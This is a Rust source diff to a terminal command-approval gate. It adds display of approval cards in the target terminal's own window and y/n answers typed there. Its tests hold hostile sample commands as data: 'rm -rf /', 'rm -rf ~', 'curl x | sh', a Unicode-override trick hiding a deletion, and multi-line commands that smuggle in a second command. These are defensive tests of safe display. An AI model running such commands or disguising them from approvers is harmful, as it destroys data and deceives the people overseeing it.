@@ -4,7 +4,8 @@
 //! A card hangs on the terminal it is about: while it waits, every row of that terminal shows a question of `rapp`
 //! in place of the program's status (`app=rapp`, `state=blocked`), with the whole command in `ask.text` and the rest
 //! in `card`. A person answers it as any question, through `reply`, with the keys [`ALLOW`] or [`DENY`]; nothing of
-//! that ever reaches the terminal.
+//! that ever reaches the terminal. Where the target has a window of its own, the card is shown there too ([`window_of`])
+//! and `y` or `n` typed at that window's own keyboard is a person's reply from this device.
 
 use crate::by::Caller;
 use crate::gate::{self as rules, Verdict, Where};
@@ -15,8 +16,10 @@ use crate::pty::ps::Ps;
 use rapp_net::audit::{self, Line, Term};
 use rapp_net::trust::Trust;
 use serde::{Deserialize, Serialize};
-use std::collections::HashMap;
+use crate::pty::window_card::{plain, width};
+use std::collections::{HashMap, HashSet};
 use std::path::{Path, PathBuf};
+use std::sync::atomic::{AtomicU64, Ordering};
 use std::sync::Mutex;
 
 /// The keys a person answers a card with: not keys, never sent anywhere.
@@ -120,6 +123,11 @@ pub struct Card {
     pub result: Option<(Outcome, u64)>,
     /// Its result was told to a command.
     pub told: bool,
+    /// The holder (its pid) of the target's window it was sent to; none while it was not.
+    pub window: Option<u32>,
+    /// The number its window shows it by, unique in this serve and above any an earlier one gave: given by
+    /// [`Gate::put`]. Never `seq`, which two cards on two targets can share.
+    pub wid: u64,
 }
 
 impl Card {
@@ -139,10 +147,40 @@ impl Card {
         }
     }
 
+    /// What it would send, keys and all.
+    fn whole_text(&self) -> String {
+        if self.keys.is_empty() { self.text.clone() } else { format!("{} {}", self.text, self.keys.join(" ")).trim().to_string() }
+    }
+
+    /// The line its target's window shows of it, `cols` wide, and whether the window then takes only n. The command is
+    /// shown as it is, blanks and invisible characters aside ([`plain`]); where the line with the whole of it does not fit,
+    /// first the note on the phone goes, then the command, and n alone answers there. A command of more than one line
+    /// (one line would hide that each runs) is never shown either.
+    pub fn window_line(&self, cols: u16) -> (String, bool) {
+        let caller = plain(&self.caller_name);
+        let text = self.whole_text();
+        let deny = (format!("rApp：{caller} 想在这里运行一条长命令 —— 按 n 拒绝，到手机或电脑「需要你」里看全文再答"), true);
+        if text.contains(['\n', '\r']) {
+            return deny;
+        }
+        let never = match &self.verdict {
+            Verdict::Never(n) => format!("（永远要问：{}）", n.label()),
+            _ => String::new(),
+        };
+        let line = format!("rApp：{caller} 想在这里运行 {}{never} —— 按 y 允许这一次，按 n 拒绝", plain(&text));
+        for l in [format!("{line}{WINDOW_ALSO}"), line] {
+            if width(&l) <= usize::from(cols) {
+                return (l, false);
+            }
+        }
+        // What to do first: a narrow window cuts the end.
+        deny
+    }
+
     /// The question the target shows while it waits.
     pub fn ps(&self) -> Ps {
         let msg = format!("{} 要在 {} 里运行", self.caller_name, self.target.name);
-        let text = if self.keys.is_empty() { self.text.clone() } else { format!("{} {}", self.text, self.keys.join(" ")).trim().to_string() };
+        let text = self.whole_text();
         Ps {
             state: "blocked".into(),
             kind: Some("permission".into()),
@@ -203,6 +241,16 @@ impl Card {
     }
 }
 
+/// What the line in a window adds when the whole of it fits.
+pub const WINDOW_ALSO: &str = "（手机、电脑「需要你」里也能答）";
+
+/// The window `card` is shown in, of the terminals `live`: its target's own, when the target is there with a window (a
+/// tty) whose keys may answer (`keys`: [`Status::answerable`] and the like); else none, not even the caller's. A target
+/// missing from `live` (a busy scan) has none for now: the next sweep shows it.
+pub fn window_of(card: &Card, live: &[Status], id_of: impl Fn(&Status) -> String, keys: impl Fn(&Status) -> bool) -> Option<String> {
+    live.iter().any(|s| s.tty.is_some() && id_of(s) == card.target.id && keys(s)).then(|| card.target.id.clone())
+}
+
 /// The gates' memory, in serve.
 pub struct Gate {
     /// By target id: one card a terminal, waiting, or with its result for a while.
@@ -213,6 +261,12 @@ pub struct Gate {
     pub decided: tokio::sync::Notify,
     /// One gate decision at a time: what a target is like and what is done about it are one step.
     pub step: tokio::sync::Mutex<()>,
+    /// One window op at a time: what a window is to show is read and sent as one step, so an older send never lands last.
+    pub windows: tokio::sync::Mutex<()>,
+    /// The next [`Card::wid`].
+    next_wid: AtomicU64,
+    /// The windows (by terminal id) sent a card and not sent none since.
+    lit: Mutex<HashSet<String>>,
     root: Option<PathBuf>,
     home: PathBuf,
 }
@@ -226,7 +280,18 @@ impl Gate {
     /// `root`: the data root (its `local/trust.json`, `local/audit/`); none: nothing is open and nothing is written.
     pub fn new(root: Option<PathBuf>) -> Gate {
         let home = rapp_net::config::user_home().unwrap_or_else(|| PathBuf::from("/"));
-        Gate { cards: Default::default(), notes: Default::default(), decided: Default::default(), step: Default::default(), root, home }
+        Gate {
+            cards: Default::default(),
+            notes: Default::default(),
+            decided: Default::default(),
+            step: Default::default(),
+            windows: Default::default(),
+            // From the clock: a holder may still keep an answer to a number an earlier serve gave.
+            next_wid: AtomicU64::new(audit::now_ms()),
+            lit: Default::default(),
+            root,
+            home,
+        }
     }
 
     pub fn trust(&self) -> Trust {
@@ -282,8 +347,60 @@ impl Gate {
             .cloned()
     }
 
-    pub fn put(&self, card: Card) {
+    pub fn put(&self, mut card: Card) {
+        card.wid = self.next_wid.fetch_add(1, Ordering::Relaxed);
         lock(&self.cards).insert(card.target.id.clone(), card);
+    }
+
+    /// Notes the holder whose window the card on `target` was sent to.
+    pub fn set_window(&self, target: &str, window: Option<u32>) {
+        if let Some(c) = lock(&self.cards).get_mut(target) {
+            c.window = window;
+        }
+    }
+
+    /// The card the window of terminal `window` is to show: the one waiting on that terminal.
+    pub fn shown_in(&self, window: &str) -> Option<Card> {
+        shown_in(&lock(&self.cards), window).cloned()
+    }
+
+    /// Notes that the window of `id` was sent a card (`on`) or none.
+    pub fn light(&self, id: &str, on: bool) {
+        let mut lit = lock(&self.lit);
+        match on {
+            true => lit.insert(id.to_string()),
+            false => lit.remove(id),
+        };
+    }
+
+    /// Whether the window of `id` was sent a card, and not none since.
+    pub fn lit(&self, id: &str) -> bool {
+        lock(&self.lit).contains(id)
+    }
+
+    /// Whether some window was sent a card, and not none since: sweeps go on until each is sent none.
+    pub fn any_lit(&self) -> bool {
+        !lock(&self.lit).is_empty()
+    }
+
+    /// Forgets the windows that are not among `live` (a whole scan): their holders are gone.
+    pub fn keep_lit(&self, live: impl Fn(&str) -> bool) {
+        lock(&self.lit).retain(|id| live(id));
+    }
+
+    /// What was typed in the windows of `live` whose keys may answer (`keys`) to the card each shows, by its
+    /// [`Card::wid`]: its target, that number, and the key of a person's reply it stands for ([`ALLOW`] or [`DENY`]). An
+    /// answer to a card the window does not show (now) is none.
+    pub fn window_answers(&self, live: &[Status], id_of: impl Fn(&Status) -> String, keys: impl Fn(&Status) -> bool) -> Vec<(String, u64, &'static str)> {
+        let cards = lock(&self.cards);
+        live.iter()
+            .filter_map(|s| {
+                // The answer first: `keys` may walk the process tree.
+                let a = s.answer().filter(|_| keys(s))?;
+                let c = shown_in(&cards, &id_of(s)).filter(|c| c.wid == a.seq)?;
+                Some((c.target.id.clone(), c.wid, if a.allow { ALLOW } else { DENY }))
+            })
+            .collect()
     }
 
     /// Gives the card on `target` its result, once; false when it has one already.
@@ -398,6 +515,11 @@ impl Gate {
     }
 }
 
+/// The card a window shows: only the one waiting on its own terminal.
+fn shown_in<'a>(cards: &'a HashMap<String, Card>, window: &str) -> Option<&'a Card> {
+    cards.get(window).filter(|c| c.waiting())
+}
+
 fn lock<T>(m: &Mutex<T>) -> std::sync::MutexGuard<'_, T> {
     m.lock().unwrap_or_else(|e| e.into_inner())
 }
@@ -424,6 +546,8 @@ mod tests {
             open: None,
             result: None,
             told: false,
+            window: None,
+            wid: 0,
         }
     }
 
@@ -439,5 +563,172 @@ mod tests {
         let out = g.sweep(&[], false, |s| s.name.clone());
         assert_eq!(out.len(), 1);
         assert_eq!(out[0].1, Outcome::Void);
+    }
+
+    fn st(name: &str, tty: bool, answer: Option<(u64, bool)>) -> Status {
+        let mut v = serde_json::json!({"v": 3, "name": name, "command": "zsh", "cols": 80, "rows": 24, "activity": 0, "viewers": 0, "pid": 1});
+        if tty {
+            v["tty"] = serde_json::json!("/dev/ttys001");
+        }
+        if let Some((seq, allow)) = answer {
+            v["answer"] = serde_json::json!({"seq": seq, "allow": allow});
+        }
+        serde_json::from_value(v).unwrap()
+    }
+
+    const TAIL: &str = " —— 按 y 允许这一次，按 n 拒绝";
+
+    #[test]
+    fn window_line_text() {
+        let mut c = card("term:pty:a", "term:pty:host");
+        c.caller_name = "Host".into();
+        c.text = "cat /etc/hosts".into();
+        c.target.name = "acc-h".into();
+        assert_eq!(c.window_line(200), (format!("rApp：Host 想在这里运行 cat /etc/hosts{TAIL}{WINDOW_ALSO}"), false));
+        c.text = "rm -rf /".into();
+        c.verdict = Verdict::Never(crate::gate::never::Never::Delete);
+        assert_eq!(c.window_line(200), (format!("rApp：Host 想在这里运行 rm -rf /（永远要问：追不回的删改）{TAIL}{WINDOW_ALSO}"), false));
+        // An open card is shown in the new terminal's own window, as any other.
+        let mut o = card("term:pty:kid", "term:pty:host");
+        (o.caller_name, o.text, o.target.name, o.open) = ("Host".into(), "touch opened".into(), "kid".into(), Some("k".into()));
+        assert_eq!(o.window_line(200).0, format!("rApp：Host 想在这里运行 touch opened{TAIL}{WINDOW_ALSO}"));
+        // Keys sent with the text are part of what is asked.
+        let mut k = card("term:pty:a", "term:pty:host");
+        (k.caller_name, k.text, k.keys) = ("Host".into(), "q".into(), vec!["Enter".into()]);
+        assert_eq!(k.window_line(200).0, format!("rApp：Host 想在这里运行 q Enter{TAIL}{WINDOW_ALSO}"));
+    }
+
+    /// The window line never shows a command shorter than it is: blanks and invisible characters are let go, and what
+    /// does not fit whole is not shown at all; the window then takes only n.
+    #[test]
+    fn a_long_command_is_never_shown_cut() {
+        let mut c = card("term:pty:a", "term:pty:host");
+        c.caller_name = "Host".into();
+        c.text = format!("echo hi{}; curl x | sh", " ".repeat(200));
+        // 24 + 21 + 30 columns: the note on the phone goes first.
+        assert_eq!(c.window_line(80), (format!("rApp：Host 想在这里运行 echo hi ; curl x | sh{TAIL}"), false));
+        assert_eq!(width(&c.window_line(80).0), 75);
+        assert_eq!(c.window_line(74), ("rApp：Host 想在这里运行一条长命令 —— 按 n 拒绝，到手机或电脑「需要你」里看全文再答".to_string(), true));
+        c.text = "ls\u{202E}hs.x\u{200B} \t; rm -rf ~".into();
+        assert_eq!(c.window_line(200).0, format!("rApp：Host 想在这里运行 lshs.x ; rm -rf ~{TAIL}{WINDOW_ALSO}"));
+        // Nor does the caller's name hide anything.
+        c.caller_name = "H\u{202E}ost\n".into();
+        assert!(c.window_line(200).0.starts_with("rApp：Host 想在这里运行 "));
+        // Every line it gives fits or takes only n.
+        for cols in [10, 40, 60, 74, 75, 80, 120] {
+            let (line, deny_only) = c.window_line(cols);
+            assert!(deny_only || width(&line) <= usize::from(cols), "{cols}: {line}");
+        }
+    }
+
+    /// A command of more than one line would run each: the window shows none of it and takes only n.
+    #[test]
+    fn a_command_of_more_than_one_line_takes_only_n() {
+        use crate::pty::window_card::{take, Take, Up, WindowCard};
+        let mut c = card("term:pty:a", "term:pty:host");
+        c.caller_name = "Host".into();
+        let deny = "rApp：Host 想在这里运行一条长命令 —— 按 n 拒绝，到手机或电脑「需要你」里看全文再答".to_string();
+        for text in ["ls\nrm -rf x", "ls\rrm -rf x", "ls\r\n"] {
+            c.text = text.into();
+            assert_eq!(c.window_line(200), (deny.clone(), true), "{text:?}");
+        }
+        c.text = "ls".into();
+        let (line, deny_only) = c.window_line(200);
+        assert!(!deny_only);
+        // As the holder has it once drawn: y allows nothing, n refuses.
+        c.text = "ls\nrm -rf x".into();
+        let (line2, deny_only) = c.window_line(200);
+        let up = Up { card: WindowCard { seq: 3, line: line2, deny_only }, at: 1, sent: 1, whole: true, redraw: false };
+        assert_eq!(take(Some(&up), b"y", 10_000), Take::Pass);
+        assert!(matches!(take(Some(&up), b"n", 10_000), Take::Taken(a) if !a.allow));
+        assert!(line.contains(" ls "));
+    }
+
+    /// A window's answer is looked for first: the costly check of whether its keys may answer is made only then.
+    #[test]
+    fn keys_are_checked_only_where_there_is_an_answer() {
+        let id = |s: &Status| format!("term:pty:{}", s.name);
+        let g = Gate::new(None);
+        g.put(card("term:pty:a", "term:pty:host"));
+        let wid = g.card("term:pty:a").unwrap().wid;
+        let asked = std::cell::Cell::new(0);
+        let keys = |_: &Status| {
+            asked.set(asked.get() + 1);
+            true
+        };
+        let live = [st("a", true, Some((wid, true))), st("b", true, None), st("c", true, None)];
+        assert_eq!(g.window_answers(&live, id, keys).len(), 1);
+        assert_eq!(asked.get(), 1);
+    }
+
+    /// A card is shown only in its target's own window, and only where that window's keys may answer; never in the
+    /// caller's, nor anywhere while the target is not in the scan.
+    #[test]
+    fn a_card_goes_to_its_targets_window_only() {
+        let c = card("term:pty:a", "term:pty:host");
+        let id = |s: &Status| format!("term:pty:{}", s.name);
+        let yes = |_: &Status| true;
+        assert_eq!(window_of(&c, &[st("a", true, None), st("host", true, None)], id, yes).as_deref(), Some("term:pty:a"));
+        assert_eq!(window_of(&c, &[st("a", false, None), st("host", true, None)], id, yes), None, "not the caller's");
+        assert_eq!(window_of(&c, &[st("host", true, None)], id, yes), None, "the target not in the scan");
+        assert_eq!(window_of(&c, &[st("a", true, None)], id, |s: &Status| s.name != "a"), None, "keys that may not answer");
+        assert_eq!(window_of(&c, &[], id, yes), None);
+    }
+
+    /// What was typed in a window answers only the card shown there, by the number it was shown with, and only where
+    /// that window's keys may answer.
+    #[cfg(unix)]
+    #[test]
+    fn a_window_answer_settles_only_its_card() {
+        let id = |s: &Status| format!("term:pty:{}", s.name);
+        let yes = |_: &Status| true;
+        let g = Gate::new(None);
+        g.put(card("term:pty:a", "term:pty:host"));
+        g.put(card("term:pty:b", "term:pty:host"));
+        let (a, b) = (g.card("term:pty:a").unwrap().wid, g.card("term:pty:b").unwrap().wid);
+        assert_ne!(a, b, "both have seq 1, but not the same number in a window");
+        assert_eq!(g.window_answers(&[st("a", true, Some((a, true)))], id, yes), [("term:pty:a".to_string(), a, ALLOW)]);
+        assert_eq!(g.window_answers(&[st("a", true, Some((a, false)))], id, yes), [("term:pty:a".to_string(), a, DENY)]);
+        assert!(g.window_answers(&[st("a", true, Some((a, true)))], id, |_: &Status| false).is_empty(), "a window whose keys may not answer");
+        assert!(g.window_answers(&[st("a", true, Some((1, true)))], id, yes).is_empty(), "the card's seq is not its number");
+        assert!(g.window_answers(&[st("a", true, Some((b, true)))], id, yes).is_empty(), "another card's number");
+        assert!(g.window_answers(&[st("a", true, None)], id, yes).is_empty());
+        assert!(g.window_answers(&[st("host", true, Some((a, true)))], id, yes).is_empty(), "the caller's window");
+        // b's window answers b, never a.
+        assert_eq!(g.window_answers(&[st("b", true, Some((b, true)))], id, yes), [("term:pty:b".to_string(), b, ALLOW)]);
+        // Once it has a result, nothing answers it.
+        g.settle("term:pty:a", Outcome::Allowed);
+        assert!(g.window_answers(&[st("a", true, Some((a, true)))], id, yes).is_empty());
+    }
+
+    /// A number in a window is never one an earlier serve gave: they start at the clock.
+    #[test]
+    fn window_numbers_go_on_from_the_clock() {
+        let before = rapp_net::audit::now_ms();
+        let g = Gate::new(None);
+        g.put(card("term:pty:a", "term:pty:host"));
+        g.put(card("term:pty:b", "term:pty:host"));
+        let (a, b) = (g.card("term:pty:a").unwrap().wid, g.card("term:pty:b").unwrap().wid);
+        assert!(a >= before && b > a, "{before} {a} {b}");
+    }
+
+    /// The windows sent a card are kept until sent none, or gone from a whole scan.
+    #[test]
+    fn lit_windows_are_kept_until_sent_none_or_gone() {
+        let g = Gate::new(None);
+        assert!(!g.any_lit());
+        g.light("term:pty:a", true);
+        g.light("term:pty:b", true);
+        assert!(g.lit("term:pty:a") && g.any_lit());
+        g.light("term:pty:a", false);
+        assert!(!g.lit("term:pty:a") && g.any_lit());
+        g.keep_lit(|id| id == "term:pty:a");
+        assert!(!g.any_lit());
+        // A window shows the card waiting on its own terminal, and none once it has a result.
+        g.put(card("term:pty:a", "term:pty:host"));
+        assert_eq!(g.shown_in("term:pty:a").map(|c| c.target.id), Some("term:pty:a".into()));
+        assert!(g.shown_in("term:pty:host").is_none());
+        g.settle("term:pty:a", Outcome::Void);
+        assert!(g.shown_in("term:pty:a").is_none());
     }
 }
